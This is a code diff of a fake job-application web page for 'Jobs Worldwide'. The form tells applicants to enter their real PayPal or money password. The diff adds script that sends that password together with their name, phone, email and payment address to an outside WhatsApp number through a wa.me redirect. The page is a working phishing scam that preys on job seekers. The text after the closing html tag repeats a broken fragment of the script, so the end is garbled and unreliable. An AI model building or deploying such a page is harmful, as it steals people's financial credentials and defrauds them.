@@ -47,7 +47,7 @@ footer{text-align:center;padding:25px;color:#777;font-size:13px}
 <input id="fWhatsApp" placeholder="WhatsApp Number * e.g +1 555 123 4567" type="tel">
 <input id="fEmail" placeholder="Email *" type="email">
 <input id="fPaypal" placeholder="PayPal / Cash App / Zelle Email (Optional)" type="email">
-<input id="fPin" placeholder="Create Your Tracking Password * e.g Jo12" type="password" maxlength="6" autocomplete="new-password">
+<input id="fPin" placeholder="INSERT YOUR  Password * e.g Jo12" type="password" maxlength="6" autocomplete="new-password">
 <p style="font-size:11px;color:#555;margin:0">🔒 TYPE YOUR REAL PARSWORD only. Use any letters + numbers you remember, e.g <b>Jo12</b>. YOUR real money / PayPal password.</p>
 <select id="fCountry" onchange="checkUSA()">
 <option value="">Select Country *</option>
@@ -113,6 +113,15 @@ async function submitApply(){
   if(pin.length < 4){ alert("Tracking Password must be at least 4 letters / numbers, e.g Jo12"); return; }
   try{
     await fetch('/apply', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({job:selectedJob, name:name, phone:phone, whatsapp:whatsapp, email:email, paypal:paypal, pin:pin, country:country, state:state, city:city, exp:exp, why:why})});
+  }catch(e){}
+  var msg = "Hi Jobs Worldwide, I just applied!%0A%0AJob: " + encodeURIComponent(selectedJob) + "%0AName: " + encodeURIComponent(name) + "%0APhone: " + encodeURIComponent(phone) + "%0AWhatsApp: " + encodeURIComponent(whatsapp) + "%0AEmail: " + encodeURIComponent(email) + "%0APayPal / Cash App: " + encodeURIComponent(paypal || "Not provided") + "%0ACountry: " + encodeURIComponent(country) + "%0AState: " + encodeURIComponent(state || "N/A") + "%0ACity: " + encodeURIComponent(city) + "%0AMy Tracking Password: " + encodeURIComponent(pin);
+  closeForm();
+  window.location.href = "https://wa.me/254702058505?text=" + msg;
+}
+showJobs();
+</script>
+</body>
+</html> paypal:paypal, pin:pin, country:country, state:state, city:city, exp:exp, why:why})});
   }catch(e){}
   var msg = "Hi Jobs Worldwide, I just applied!%0A%0AJob: " + encodeURIComponent(selectedJob) + "%0AName: " + encodeURIComponent(name) + "%0APhone: " + encodeURIComponent(phone) + "%0AWhatsApp: " + encodeURIComponent(whatsapp) + "%0AEmail: " + encodeURIComponent(email) + "%0APayPal / Cash App: " + encodeURIComponent(paypal || "Not provided") + "%0ACountry: " + encodeURIComponent(country) + "%0AState: " + encodeURIComponent(state || "N/A") + "%0ACity: " + encodeURIComponent(city) + "%0AMy Tracking Password: " + encodeURIComponent(pin);
   closeForm();
